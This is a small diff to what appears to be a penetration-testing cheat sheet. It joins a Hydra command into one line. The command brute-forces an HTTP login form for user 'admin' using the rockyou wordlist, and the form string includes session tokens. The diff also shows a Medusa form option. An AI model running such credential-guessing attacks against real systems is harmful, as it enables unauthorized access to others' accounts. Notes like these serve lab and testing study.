@@ -20,8 +20,7 @@ Notes: Need to use BurpSuite to capture post request parameters
 *  `-m FORM-DATA:"post?u=&p=&Login=Login"`
 
 ### Hydra
-* `hydra -l admin -P /usr/share/wordlists/rockyou.txt victim-ip \` 
-* ` http-post-form "/backend/backend/auth/signin:_session_key=9QGD43r7Xdek5yh20YNcBLzVcHXxfaBKPNhnygC2&_token=R9TYkP5uOHhpGkojRqsHcdl2DIHqlCaficKdAjkm&postback=1&login=^USER^&password=^PASS^:F=Forgot"`
+* `hydra -l admin -P /usr/share/wordlists/rockyou.txt victim-ip http-post-form "/backend/backend/auth/signin:_session_key=9QGD43r7Xdek5yh20YNcBLzVcHXxfaBKPNhnygC2&_token=R9TYkP5uOHhpGkojRqsHcdl2DIHqlCaficKdAjkm&postback=1&login=^USER^&password=^PASS^:F=Forgot"`
 
 ## Wordpress scan
 Do 'non-intrusive' checks ...
